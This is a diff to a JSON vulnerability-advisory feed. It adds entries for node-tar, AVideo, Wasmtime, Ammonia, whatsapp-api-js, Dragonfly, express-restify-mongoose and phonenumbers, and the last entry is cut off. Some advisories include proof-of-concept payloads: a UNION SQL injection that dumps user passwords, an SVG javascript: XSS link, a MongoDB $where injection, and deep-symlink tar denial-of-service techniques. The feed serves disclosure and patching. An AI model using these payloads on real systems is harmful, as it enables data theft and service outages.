@@ -1,6 +1,6 @@
 {
-  "generatedAt": "2026-12-07T12:33:12.080Z",
-  "count": 923,
+  "generatedAt": "2026-12-08T01:13:19.448Z",
+  "count": 946,
   "advisories": [
     {
       "id": "CVE-2025-3248",
@@ -12345,6 +12345,43 @@
       "epss": 0.0078
     },
     {
+      "id": "CVE-2026-140119",
+      "ghsaId": "GHSA-5qxq-cgm8-6j7r",
+      "cve": "CVE-2026-140119",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "node-tar async extract: deep symlink linkpath reaches quadratic getDirs, causing uncatchable heap-exhaustion DoS",
+      "description": "## Summary\n\nnode-tar's default asynchronous extractor (`tar.extract({file})` and the `Unpack` stream) serializes overlapping filesystem operations through a `PathReservations` system. For a symbolic-link or hardlink entry, the filesystem check reserves both the entry path and its link target (`entry.linkpath`), and `reserve()` expands every reserved path into its full chain of ancestor directories via the `getDirs` helper in `src/path-reservations.ts`. `getDirs` rebuilds a growing path prefix with `join()` once per path segment, so it costs O(N^2) time and retains O(N^2) memory in the number of segments. The depth limit that bounds how deep an entry may be (added when the folders-depth denial-of-service issue was remediated) is applied only to `entry.path`; `entry.linkpath` is passed through the absolute-path stripper, which only rejects `..`. An unauthenticated attacker who supplies a crafted archive whose single member is a symlink with a very deep `linkpath` of the form `a/a/a/...` reaches `getDirs` with no depth bound. Because the quadratic blowup runs synchronously inside the parser write path and exhausts the heap, it aborts the Node.js process with an uncatchable fatal out-of-memory error. A 26 KB archive is sufficient on a default (about 2 GB) heap.\n\n## Root Cause\n\nThe extractor enforces a depth invariant (`maxDepth`, default 1024) to prevent path-component-depth resource exhaustion, but it enforces that invariant on only one of the two attacker-controlled path fields. The check in `Unpack` measures the segment count of `entry.path`; `entry.linkpath` never has its depth measured. The absolute-path stripper applied to `linkpath` rejects only `..` sequences and cwd escapes, so a deep but relative `linkpath` survives validation intact and flows into the path-reservation machinery, where the `getDirs` helper is quadratic in the segment count. The same quadratic sink is reachable through `entry.path` as well, but that field is bounded by the depth check, so in practice the unbounded `linkpath` is the exploitable route.\n\n```text\nAffected components (repository-relative):\n- src/path-reservations.ts, getDirs (line 25): split('/').slice(0,-1).reduce with join(prev, seg) rebuilds a growing prefix per segment -> O(N^2) time and O(N^2) retained memory.\n- src/path-reservations.ts, PathReservations.reserve (line 52): maps every reserved path (including the deep entry.linkpath) through getDirs with no depth bound.\n- src/unpack.ts, Unpack CHECKPATH (line 320): app",
+      "publishedAt": "2026-12-07T15:34:40Z",
+      "updatedAt": "2026-12-07T15:34:42Z",
+      "url": "https://github.com/advisories/GHSA-5qxq-cgm8-6j7r",
+      "references": [
+        "https://github.com/isaacs/node-tar/security/advisories/GHSA-5qxq-cgm8-6j7r",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-140119",
+        "https://github.com/isaacs/node-tar/commit/73b352e0010d6c99794ea7374800816a46d3bdb2",
+        "https://github.com/isaacs/node-tar/releases/tag/v8.0.0",
+        "https://github.com/advisories/GHSA-5qxq-cgm8-6j7r"
+      ],
+      "patchUrls": [
+        "https://github.com/isaacs/node-tar/commit/73b352e0010d6c99794ea7374800816a46d3bdb2"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "tar",
+          "lt": "8.0.0",
+          "id": "CVE-2026-140119",
+          "ghsaId": "GHSA-5qxq-cgm8-6j7r",
+          "cve": "CVE-2026-140119",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "node-tar async extract: deep symlink linkpath reaches quadratic getDirs, causing uncatchable heap-exhaustion DoS"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0077
+    },
+    {
       "id": "CVE-2026-145367",
       "ghsaId": "GHSA-2crx-44xc-8wq7",
       "cve": "CVE-2026-145367",
@@ -19418,6 +19455,42 @@
       "epss": 0.0057
     },
     {
+      "id": "CVE-2026-33767",
+      "ghsaId": "GHSA-fj74-qxj7-r3vc",
+      "cve": "CVE-2026-33767",
+      "cwe": "CWE-89",
+      "sev": "high",
+      "summary": "AVideo has SQL Injection via Partial Prepared Statement — videos_id Concatenated Directly into Query",
+      "description": "### Summary\n\nIn `objects/like.php`, the `getLike()` method constructs a SQL query using a prepared statement placeholder (`?`) for `users_id` but directly concatenates `$this->videos_id` into the query string without parameterization. An attacker who can control the `videos_id` value (via a crafted request) can inject arbitrary SQL, bypassing the partial prepared-statement protection.\n\n### Details\n\n**File:** `objects/like.php`\n\n**Vulnerable code:**\n```php\n$sql = \"SELECT * FROM likes WHERE users_id = ? AND videos_id = \".$this->videos_id.\" LIMIT 1;\";\n$res = sqlDAL::readSql($sql, \"i\", [$this->users_id]);\n```\n\nThe query mixes a parameterized placeholder for `users_id` with raw string concatenation for `videos_id`. The `$this->videos_id` value originates from user-supplied request input (typically a POST/GET parameter identifying the video being liked/disliked) and is not cast to integer or validated before being embedded in the SQL string.\n\nAll other queries in the same file correctly use `?` placeholders for both columns:\n```php\n// Correct pattern used elsewhere:\n$sql = \"SELECT count(*) as total FROM likes WHERE videos_id = ? AND like = 1\";\n```\n\nThe inconsistency means any attacker who can submit a like/dislike action with a crafted `videos_id` can inject SQL. Since like/dislike actions are typically available to any authenticated user, the attack surface is broad.\n\n### PoC\n\nAn attacker sends a like request with an injected `videos_id`:\n```\nPOST /objects/likeAjax.json.php\nvideos_id=1 UNION SELECT user,password,3,4,5,6,7,8 FROM users-- -\n```\n\nThis causes the backend to execute:\n```sql\nSELECT * FROM likes WHERE users_id = 1 AND videos_id = 1 UNION SELECT user,password,3,4,5,6,7,8 FROM users-- - LIMIT 1;\n```\n\nResult: full database read — user credentials, emails, private content, and any other data accessible to the MySQL user.\n\n### Impact\n\n- **Severity:** High\n- **Authentication required:** Yes (must be logged in to like a video), but all registered users qualify\n- **Impact:** Full database read via UNION-based injection; potential for data modification or deletion depending on DB user privileges\n- **Fix:** Replace the concatenation with a second `?` placeholder and pass `$this->videos_id` as a bound integer parameter",
+      "publishedAt": "2026-03-26T18:12:33Z",
+      "updatedAt": "2026-12-07T18:37:50Z",
+      "url": "https://github.com/advisories/GHSA-fj74-qxj7-r3vc",
+      "references": [
+        "https://github.com/WWBN/AVideo/security/advisories/GHSA-fj74-qxj7-r3vc",
+        "https://github.com/WWBN/AVideo/commit/0215d3c4f1ee748b8880254967b51784b8ac4080",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-33767",
+        "https://github.com/advisories/GHSA-fj74-qxj7-r3vc"
+      ],
+      "patchUrls": [
+        "https://github.com/WWBN/AVideo/commit/0215d3c4f1ee748b8880254967b51784b8ac4080"
+      ],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "wwbn/avideo",
+          "lt": "29.0",
+          "id": "CVE-2026-33767",
+          "ghsaId": "GHSA-fj74-qxj7-r3vc",
+          "cve": "CVE-2026-33767",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "AVideo has SQL Injection via Partial Prepared Statement — videos_id Concatenated Directly into Query"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0056
+    },
+    {
       "id": "CVE-2026-119191",
       "ghsaId": "GHSA-rhr8-3pm8-cq29",
       "cve": "CVE-2026-119191",
@@ -21367,6 +21440,43 @@
       "epss": 0.0053
     },
     {
+      "id": "CVE-2026-140118",
+      "ghsaId": "GHSA-343g-5v7x-x325",
+      "cve": "CVE-2026-140118",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "node-tar: Uncapped linkpath drives quadratic getDirs in async path reservation causing uncatchable OOM DoS",
+      "description": "## Summary\n`tar`'s asynchronous extract path (`tar.x`, `tar.extract`, `new Unpack()`) runs an uncapped, quadratic `PathReservations.getDirs()` over `entry.linkpath`. An attacker who supplies a tar archive with a deeply-nested link target (delivered via a GNU `'K'` long-linkpath meta entry, bounded only by `maxMetaEntrySize` = 1 MB) causes O(n^2) CPU work and unbounded transient memory on the main thread, freezing the event loop and then triggering an **uncatchable** `FATAL ERROR: heap out of memory` that kills the whole Node process. A ~42 KB archive reliably crashes a default-heap Node process (verified: exit code 134 / SIGABRT; neither `try/catch` nor `process.on('uncaughtException')` intercepts).\n\n## Root Cause\nThe CVE-2024-28863 fix (GHSA-f5x3-32g6-xq36) added a `maxDepth` (default 1024) component-count cap in `Unpack[CHECKPATH]` (`src/unpack.ts:342`), but the cap is computed from `entry.path` ONLY — `parts = normalizeWindowsPath(entry.path).split('/')` (`src/unpack.ts:321-322`). `entry.linkpath` never enters that computation; its only sanitizer is `[STRIPABSOLUTEPATH]` (`src/unpack.ts:254-317`), which rejects `parts.includes('..')` but imposes no depth or length bound.\n\nIn the default async unpack path, `[ONENTRY]` routes both `Link` and `SymbolicLink` entries to `[CHECKFS]`, which pushes BOTH `entry.path` and `entry.linkpath` into `reservations.reserve()` (`src/unpack.ts:730-734`). `PathReservations.reserve()` calls `paths.map(getDirs)` (`src/path-reservations.ts:62`). `getDirs()` (`src/path-reservations.ts:25-38`) builds ancestor directories by repeatedly `join()`-ing an accumulating prefix and retaining every intermediate string, so for an n-component path it does O(n^2) character-work and holds O(n^2) transient string bytes.\n\nAn attacker delivers an arbitrarily deep `linkpath` via a standard GNU `'K'` long-linkpath meta entry (or PAX `linkpath=`), bounded only by `maxMetaEntrySize` (1 MB, `src/parse.ts:29`, enforced at `src/parse.ts:241`). A ~900 KB linkpath of single-char components (~450,000 components) drives ~10^11 char-ops and >100 GB of transient allocation. Uncompressed archives keep the decompression ratio far below the 1000 default, so the CVE-2026-59873 `maxDecompressionRatio` guard never fires.\n\n## Impact\nRemote unauthenticated denial of service (CWE-407 algorithmic complexity + CWE-400 uncontrolled resource consumption). The O(n^2) work runs synchronously on the main thread inside the `'entry'` handler (full event-loop freeze), then tr",
+      "publishedAt": "2026-12-07T15:34:18Z",
+      "updatedAt": "2026-12-07T15:34:21Z",
+      "url": "https://github.com/advisories/GHSA-343g-5v7x-x325",
+      "references": [
+        "https://github.com/isaacs/node-tar/security/advisories/GHSA-343g-5v7x-x325",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-140118",
+        "https://github.com/isaacs/node-tar/commit/73b352e0010d6c99794ea7374800816a46d3bdb2",
+        "https://github.com/isaacs/node-tar/releases/tag/v8.0.0",
+        "https://github.com/advisories/GHSA-343g-5v7x-x325"
+      ],
+      "patchUrls": [
+        "https://github.com/isaacs/node-tar/commit/73b352e0010d6c99794ea7374800816a46d3bdb2"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "tar",
+          "lt": "8.0.0",
+          "id": "CVE-2026-140118",
+          "ghsaId": "GHSA-343g-5v7x-x325",
+          "cve": "CVE-2026-140118",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "node-tar: Uncapped linkpath drives quadratic getDirs in async path reservation causing uncatchable OOM DoS"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0052
+    },
+    {
       "id": "CVE-2026-59083",
       "ghsaId": "GHSA-hcjr-322h-429r",
       "cve": "CVE-2026-59083",
@@ -21997,6 +22107,84 @@
       ],
       "kev": false,
       "epss": 0.0052
+    },
+    {
+      "id": "CVE-2026-27572",
+      "ghsaId": "GHSA-243v-98vx-264h",
+      "cve": "CVE-2026-27572",
+      "cwe": "CWE-770",
+      "sev": "medium",
+      "summary": "Wasmtime can panic when adding excessive fields to a `wasi:http/types.fields` instance",
+      "description": "### Impact\n\nWasmtime's implementation of the `wasi:http/types.fields` resource is susceptible to panics when too many fields are added to the set of headers. Wasmtime's implementation in the `wasmtime-wasi-http` crate is backed by a data structure which panics when it reaches excessive capacity and this condition was not handled gracefully in Wasmtime. Panicking in a WASI implementation is a denial-of-service vector for embedders and is treated as a security vulnerability in Wasmtime.\n\n### Patches\n\nWasmtime 24.0.6, 36.0.6, 40.0.4, 41.0.4, and 42.0.0 patch this vulnerability and return a trap to the guest instead of panicking.\n\n### Workarounds\n\nThere are no known workarounds at this time, embedders are encouraged to update to a patched version of Wasmtime.\n\n### References\n\n* [Limitations of `http::HeaderMap`](https://docs.rs/http/1.4.0/http/header/#limitations)",
+      "publishedAt": "2026-02-24T21:08:06Z",
+      "updatedAt": "2026-12-07T18:11:57Z",
+      "url": "https://github.com/advisories/GHSA-243v-98vx-264h",
+      "references": [
+        "https://github.com/bytecodealliance/wasmtime/security/advisories/GHSA-243v-98vx-264h",
+        "https://github.com/bytecodealliance/wasmtime/commit/301dc7162cca51def19131019af1187f45901c0a",
+        "https://docs.rs/http/1.4.0/http/header/#limitations",
+        "https://github.com/bytecodealliance/wasmtime/releases/tag/v24.0.6",
+        "https://github.com/bytecodealliance/wasmtime/releases/tag/v36.0.6",
+        "https://github.com/bytecodealliance/wasmtime/releases/tag/v40.0.4",
+        "https://github.com/bytecodealliance/wasmtime/releases/tag/v41.0.4",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-27572",
+        "https://rustsec.org/advisories/RUSTSEC-2026-0021.html",
+        "https://github.com/advisories/GHSA-243v-98vx-264h"
+      ],
+      "patchUrls": [
+        "https://github.com/bytecodealliance/wasmtime/commit/301dc7162cca51def19131019af1187f45901c0a"
+      ],
+      "packages": [
+        {
+          "ecosystem": "cargo",
+          "name": "wasmtime",
+          "lt": "24.0.6",
+          "id": "CVE-2026-27572",
+          "ghsaId": "GHSA-243v-98vx-264h",
+          "cve": "CVE-2026-27572",
+          "cwe": "CWE-770",
+          "sev": "medium",
+          "note": "Wasmtime can panic when adding excessive fields to a `wasi:http/types.fields` instance"
+        },
+        {
+          "ecosystem": "cargo",
+          "name": "wasmtime",
+          "ge": "25.0.0",
+          "lt": "36.0.6",
+          "id": "CVE-2026-27572",
+          "ghsaId": "GHSA-243v-98vx-264h",
+          "cve": "CVE-2026-27572",
+          "cwe": "CWE-770",
+          "sev": "medium",
+          "note": "Wasmtime can panic when adding excessive fields to a `wasi:http/types.fields` instance"
+        },
+        {
+          "ecosystem": "cargo",
+          "name": "wasmtime",
+          "ge": "37.0.0",
+          "lt": "40.0.4",
+          "id": "CVE-2026-27572",
+          "ghsaId": "GHSA-243v-98vx-264h",
+          "cve": "CVE-2026-27572",
+          "cwe": "CWE-770",
+          "sev": "medium",
+          "note": "Wasmtime can panic when adding excessive fields to a `wasi:http/types.fields` instance"
+        },
+        {
+          "ecosystem": "cargo",
+          "name": "wasmtime",
+          "ge": "41.0.0",
+          "lt": "41.0.4",
+          "id": "CVE-2026-27572",
+          "ghsaId": "GHSA-243v-98vx-264h",
+          "cve": "CVE-2026-27572",
+          "cwe": "CWE-770",
+          "sev": "medium",
+          "note": "Wasmtime can panic when adding excessive fields to a `wasi:http/types.fields` instance"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0051
     },
     {
       "id": "CVE-2026-135391",
@@ -34527,6 +34715,79 @@
       "epss": 0.0028
     },
     {
+      "id": "CVE-2026-102342",
+      "ghsaId": "GHSA-m6mh-2hw2-555x",
+      "cve": "CVE-2026-102342",
+      "cwe": "CWE-79",
+      "sev": "medium",
+      "summary": "Ammonia: Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')",
+      "description": "The following SVG will produce a link with a `javascript` scheme. If the user clicks this link, they will run it.\n\n```svg\n<svg xmlns=\"http://www.w3.org/2000/svg\">\n  <a>\n    <set attributeName=\"href\" to=\"javascript:alert('SET_XSS')\"></set>\n    <text y=\"30\">Click set</text>\n  </a>\n</svg>\n```\n\n### Impact\n\nAllows stored XSS in applications that allow the `animate` and `set` tags.\n\n### Patches\n\nFixed in 3.3.3, 4.0.3, and 4.1.4\n\n### Workarounds\n\nDo not enable the `animate` or `set` tags.\n\n### References\n\nTBD",
+      "publishedAt": "2026-09-29T23:09:16Z",
+      "updatedAt": "2026-12-07T17:53:52Z",
+      "url": "https://github.com/advisories/GHSA-m6mh-2hw2-555x",
+      "references": [
+        "https://github.com/rust-ammonia/ammonia/security/advisories/GHSA-m6mh-2hw2-555x",
+        "https://github.com/rust-ammonia/ammonia/pull/250",
+        "https://github.com/rust-ammonia/ammonia/pull/251",
+        "https://github.com/rust-ammonia/ammonia/pull/252",
+        "https://github.com/rust-ammonia/ammonia/commit/9394bd81179e756cb911314deabd943f1a9c8989",
+        "https://github.com/rust-ammonia/ammonia/commit/9e3335e2dd8ab07346ff7997f20662a3da4023f6",
+        "https://github.com/rust-ammonia/ammonia/commit/d2ae1547f478bd84d158bc5e57f5d31437dc4d8d",
+        "https://rustsec.org/advisories/RUSTSEC-2026-0213.html",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-102342",
+        "https://github.com/rust-ammonia/ammonia/releases/tag/v3.3.3",
+        "https://github.com/rust-ammonia/ammonia/releases/tag/v4.0.3",
+        "https://github.com/rust-ammonia/ammonia/releases/tag/v4.1.4"
+      ],
+      "patchUrls": [
+        "https://github.com/rust-ammonia/ammonia/pull/250",
+        "https://github.com/rust-ammonia/ammonia/pull/251",
+        "https://github.com/rust-ammonia/ammonia/pull/252",
+        "https://github.com/rust-ammonia/ammonia/commit/9394bd81179e756cb911314deabd943f1a9c8989",
+        "https://github.com/rust-ammonia/ammonia/commit/9e3335e2dd8ab07346ff7997f20662a3da4023f6",
+        "https://github.com/rust-ammonia/ammonia/commit/d2ae1547f478bd84d158bc5e57f5d31437dc4d8d"
+      ],
+      "packages": [
+        {
+          "ecosystem": "cargo",
+          "name": "ammonia",
+          "lt": "3.3.3",
+          "id": "CVE-2026-102342",
+          "ghsaId": "GHSA-m6mh-2hw2-555x",
+          "cve": "CVE-2026-102342",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Ammonia: Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')"
+        },
+        {
+          "ecosystem": "cargo",
+          "name": "ammonia",
+          "ge": "4.0.0",
+          "lt": "4.0.3",
+          "id": "CVE-2026-102342",
+          "ghsaId": "GHSA-m6mh-2hw2-555x",
+          "cve": "CVE-2026-102342",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Ammonia: Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')"
+        },
+        {
+          "ecosystem": "cargo",
+          "name": "ammonia",
+          "ge": "4.1.0",
+          "lt": "4.1.4",
+          "id": "CVE-2026-102342",
+          "ghsaId": "GHSA-m6mh-2hw2-555x",
+          "cve": "CVE-2026-102342",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "Ammonia: Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0027
+    },
+    {
       "id": "CVE-2026-144335",
       "ghsaId": "GHSA-cx2x-xp53-fq3w",
       "cve": "CVE-2026-144335",
@@ -41555,6 +41816,763 @@
       ],
       "kev": false,
       "epss": 0.0007
+    },
+    {
+      "id": "CVE-2026-84991",
+      "ghsaId": "GHSA-647v-fx48-f595",
+      "cve": "CVE-2026-84991",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "whatsapp-api-js: Pre-auth Unbounded Webhook Body Buffering DoS",
+      "description": "### Summary\nThe `whatsapp-api-js` library's built-in `node:http` and `vercel` webhook middlewares buffer the entire HTTP POST body into server memory before verifying the WhatsApp `x-hub-signature-256` signature. An unauthenticated remote attacker can POST an arbitrarily large body to the webhook endpoint, exhausting the server process's memory and causing a denial of service. No valid WhatsApp signature or credentials are required.\n\n### Details\nThe vulnerable function `parseBody()` is defined in `src/middleware/node-http.ts:49–58`:\n\n```ts\nasync function parseBody(readable: Readable) {\n    const chunks = [];\n\n    for await (const chunk of readable) {\n        chunks.push(typeof chunk === \"string\" ? Buffer.from(chunk) : chunk);\n    }\n\n    return Buffer.concat(chunks).toString(\"utf-8\");\n}\n```\n\nThe function accumulates every incoming chunk into a `chunks[]` array with no byte counter or upper bound, then calls `Buffer.concat(chunks)` to allocate the entire body as a single buffer. Signature verification (`verifyRequestSignature`) is only invoked inside `this.post()` at `src/index.ts:852–858`, which is called after `parseBody()` returns. A repository-wide search confirmed that no `bodyLimit`, `maxBody`, `Content-Length` guard, `413` response, or equivalent size restriction exists anywhere in the middleware path.\n\n**Data flow (Source → Sink):**\n1. `src/middleware/node-http.ts:27–29` — documented `createServer` route passes the external `IncomingMessage` to `Whatsapp.handle_post(request)`.\n2. `src/middleware/node-http.ts:49` — `parseBody(readable: Readable)` accepts the attacker-controlled request stream.\n3. `src/middleware/node-http.ts:52–55` — `for await` loop appends every chunk to `chunks[]` with no byte counter or upper bound.\n4. `src/middleware/node-http.ts:58` — `Buffer.concat(chunks).toString(\"utf-8\")` allocates the full attacker-controlled body in RAM.\n5. `src/middleware/node-http.ts:62–63` — only after full buffering does the code read the signature header.\n6. `src/index.ts:852–858` — `verifyRequestSignature()` is invoked inside `post()` after the body is already entirely in memory.\n\n### PoC\n**Requirements:**\n- Docker (any recent version)\n- Python 3.10+\n- The `whatsapp-api-js` repository at commit `12ec013` (version 6.2.2) present as the build context\n\n**Step 1 — Build the Docker image:**\n```sh\ndocker build -f vuln-001/Dockerfile -t whatsapp-api-js-vuln001 .\n```\n\n**Step 2 — Run the automated PoC (build + start server + attack + measure):**\n```sh\npython3",
+      "publishedAt": "2026-12-07T22:59:37Z",
+      "updatedAt": "2026-12-07T23:00:59Z",
+      "url": "https://github.com/advisories/GHSA-647v-fx48-f595",
+      "references": [
+        "https://github.com/Secreto31126/whatsapp-api-js/security/advisories/GHSA-647v-fx48-f595",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-84991",
+        "https://github.com/Secreto31126/whatsapp-api-js/commit/0e24308daeb5964fdc4e46e50766ff977b632e8b",
+        "https://github.com/Secreto31126/whatsapp-api-js/commit/f900a096abc8bda2525acf368e65f2c035098fc8",
+        "https://github.com/Secreto31126/whatsapp-api-js/releases/tag/6.2.2",
+        "https://github.com/advisories/GHSA-647v-fx48-f595"
+      ],
+      "patchUrls": [
+        "https://github.com/Secreto31126/whatsapp-api-js/commit/0e24308daeb5964fdc4e46e50766ff977b632e8b",
+        "https://github.com/Secreto31126/whatsapp-api-js/commit/f900a096abc8bda2525acf368e65f2c035098fc8"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "whatsapp-api-js",
+          "lt": "6.2.2",
+          "id": "CVE-2026-84991",
+          "ghsaId": "GHSA-647v-fx48-f595",
+          "cve": "CVE-2026-84991",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "whatsapp-api-js: Pre-auth Unbounded Webhook Body Buffering DoS"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-97379",
+      "ghsaId": "GHSA-m823-94r5-rmmj",
+      "cve": "CVE-2026-97379",
+      "cwe": "CWE-113",
+      "sev": "medium",
+      "summary": "Dragonfly: Content-Disposition CRLF Header Injection",
+      "description": "### Impact\nMalicious users could potentially upload files with filenames containing `\\r\\n` characters. If Dragonfly happens to be running in a server that is not checking/sanitizing headers for CRLF characters then it could be used to inject new headers, given that responses from Dragonfly include the header `Content-Disposition: filename=\"FILENAME\"`.\nModern Ruby web servers do tend to sanitize or check for these characters but depending on the library used it's not a given.\n\n### Patches\nPatch release with fix is v1.4.2\n\n### Workarounds\nUsers can ensure it doesn't happen if they haven't upgraded by using a web server that disallows headers containing \\r and \\n characters.\n\n### References\n[RFC7230](https://datatracker.ietf.org/doc/html/rfc7230) lays out the guidelines for HTTP headers and how they should not contain CRLF characters.",
+      "publishedAt": "2026-12-07T23:00:49Z",
+      "updatedAt": "2026-12-07T23:00:58Z",
+      "url": "https://github.com/advisories/GHSA-m823-94r5-rmmj",
+      "references": [
+        "https://github.com/markevans/dragonfly/security/advisories/GHSA-m823-94r5-rmmj",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-97379",
+        "https://github.com/markevans/dragonfly/pull/531",
+        "https://github.com/markevans/dragonfly/commit/6a4a81e765d8e3ca38836bb7044f233718319ed8",
+        "https://github.com/advisories/GHSA-m823-94r5-rmmj"
+      ],
+      "patchUrls": [
+        "https://github.com/markevans/dragonfly/pull/531",
+        "https://github.com/markevans/dragonfly/commit/6a4a81e765d8e3ca38836bb7044f233718319ed8"
+      ],
+      "packages": [
+        {
+          "ecosystem": "rubygems",
+          "name": "dragonfly",
+          "lt": "1.4.2",
+          "id": "CVE-2026-97379",
+          "ghsaId": "GHSA-m823-94r5-rmmj",
+          "cve": "CVE-2026-97379",
+          "cwe": "CWE-113",
+          "sev": "medium",
+          "note": "Dragonfly: Content-Disposition CRLF Header Injection"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-85281",
+      "ghsaId": "GHSA-5r4m-2pw8-7gvw",
+      "cve": "CVE-2026-85281",
+      "cwe": "CWE-943",
+      "sev": "high",
+      "summary": "express-restify-mongoose: NoSQL injection via unfiltered $where/$function/$accumulator in user-supplied query parameter",
+      "description": "## Summary\n\nexpress-restify-mongoose accepts arbitrary MongoDB query operators from HTTP query parameters without sanitization. An unauthenticated remote attacker can inject `$where` (or `$function`/`$accumulator` in aggregate contexts) to execute server-side JavaScript on the MongoDB instance, enabling denial of service via `sleep()`, boolean-based data exfiltration of any field value, and authentication bypass.\n\n## Affected component / versions\n\n- Package: `express-restify-mongoose` (npm)\n- Affected versions: all versions through latest (tested against 8.x)\n- Vulnerable files:\n  - `src/getQuerySchema.ts` (accepts arbitrary query objects)\n  - `src/buildQuery.ts` (passes query to Mongoose `.where()` without filtering)\n\n## Details\n\n### Root cause (CWE-943, CWE-94)\n\n`src/getQuerySchema.ts` line ~79:\n```typescript\nconst QuerySchema = z\n  .preprocess((value) => {\n    if (!allowRegex && `${value}`.toLowerCase().includes(\"$regex\")) {\n      throw new Error(\"regex_not_allowed\");\n    }\n    if (typeof value !== \"string\") {\n      return value;\n    }\n    return JSON.parse(value);\n  }, z.record(z.unknown()))   // <-- accepts ANY key including $where/$function/$accumulator\n```\n\n`src/buildQuery.ts` line ~20:\n```typescript\nif (queryOptions.query) {\n  query.where(queryOptions.query);  // <-- passes directly to Mongoose\n}\n```\n\nThe `$regex` operator is the ONLY operator checked. `$where`, `$function`, and `$accumulator` pass through unchecked. Mongoose's `sanitizeFilter` option (which blocks `$where`) is OFF by default and not enabled by express-restify-mongoose.\n\n### Reachability / trust boundary\n\nThe `query` parameter is parsed from the HTTP request's URL query string in `src/middleware/prepareQuery.ts`:\n```typescript\nreq.erm.query = getQueryOptionsSchema({ allowRegex: options.allowRegex })\n  .parse(req.query || {});\n```\n\nThe REST endpoints (`GET /api/v1/<Model>`) are public by default -- express-restify-mongoose does not add authentication middleware. Any remote client can send a crafted `query` parameter. The library explicitly intends to expose MongoDB query capabilities via REST while providing safety through schema validation (evidenced by the `$regex` check and the `allowRegex` option). The omission of `$where`/`$function`/`$accumulator` from the blocklist is an oversight, not a design choice.\n\n### Attack chain\n\n1. Attacker sends `GET /api/v1/User?query={\"$where\":\"sleep(5000)\"}` to a server using express-restify-mongoose.\n2. `prepareQuery` middleware parses the query",
+      "publishedAt": "2026-12-07T22:58:45Z",
+      "updatedAt": "2026-12-07T22:58:48Z",
+      "url": "https://github.com/advisories/GHSA-5r4m-2pw8-7gvw",
+      "references": [
+        "https://github.com/florianholzapfel/express-restify-mongoose/security/advisories/GHSA-5r4m-2pw8-7gvw",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-85281",
+        "https://github.com/florianholzapfel/express-restify-mongoose/commit/a76fa1134b102af8306ccada617f7678e65db6ba",
+        "https://github.com/florianholzapfel/express-restify-mongoose/commit/db9b8dcc0539a8f4ec5149e93840b95d47dcfd83",
+        "https://github.com/florianholzapfel/express-restify-mongoose/releases/tag/9.0.13",
+        "https://github.com/advisories/GHSA-5r4m-2pw8-7gvw"
+      ],
+      "patchUrls": [
+        "https://github.com/florianholzapfel/express-restify-mongoose/commit/a76fa1134b102af8306ccada617f7678e65db6ba",
+        "https://github.com/florianholzapfel/express-restify-mongoose/commit/db9b8dcc0539a8f4ec5149e93840b95d47dcfd83"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "express-restify-mongoose",
+          "lt": "9.0.13",
+          "id": "CVE-2026-85281",
+          "ghsaId": "GHSA-5r4m-2pw8-7gvw",
+          "cve": "CVE-2026-85281",
+          "cwe": "CWE-943",
+          "sev": "high",
+          "note": "express-restify-mongoose: NoSQL injection via unfiltered $where/$function/$accumulator in user-supplied query parameter"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-81492",
+      "ghsaId": "GHSA-4h7c-rcfg-mqmw",
+      "cve": "CVE-2026-81492",
+      "cwe": "CWE-400",
+      "sev": "medium",
+      "summary": "phonenumbers: Unbounded allocation in Format()/IsValidNumber() via untrusted PhoneNumber.NumberOfLeadingZeros",
+      "description": "### Summary\n`GetNationalSignificantNumber()` allocates a byte slice whose length is taken directly from the `number_of_leading_zeros` field of the `PhoneNumber` protobuf message, with no upper bound. This function is called transitively by `Format`, `FormatByPattern`, `IsValidNumber`, `GetNumberType`, `GetRegionCodeForNumber`, `IsPossibleNumber`, `GetTimezonesForNumber` and others. An application that receives a `*phonenumbers.PhoneNumber` from an untrusted source (gRPC, protobuf/JSON on a message queue, etc.) and then formats or validates it can be driven to allocate up to ~2 GiB per call from a ~15-byte wire message, causing out-of-memory denial of service.\n\n### Details\n**Affected versions:** `<= v1.8.0` and `>= 2.0.0, < 2.0.4`\n\nRoot cause is in `phonenumberutil.go` (named `phonenumbers.go` prior to v1.8.0), function `GetNationalSignificantNumber`, lines 1494–1506 in v1.8.0:\n\n```go\nfunc GetNationalSignificantNumber(number *PhoneNumber) string {\n    // If leading zero(s) have been set, we prefix this now. Note this\n    // is not a national prefix.\n    nationalNumber := NewBuilder(nil)\n    // Guard GetNumberOfLeadingZeros() > 0 to match upstream and to avoid a\n    // make([]byte, n) panic on a negative count (an invalid but possible input).\n    if 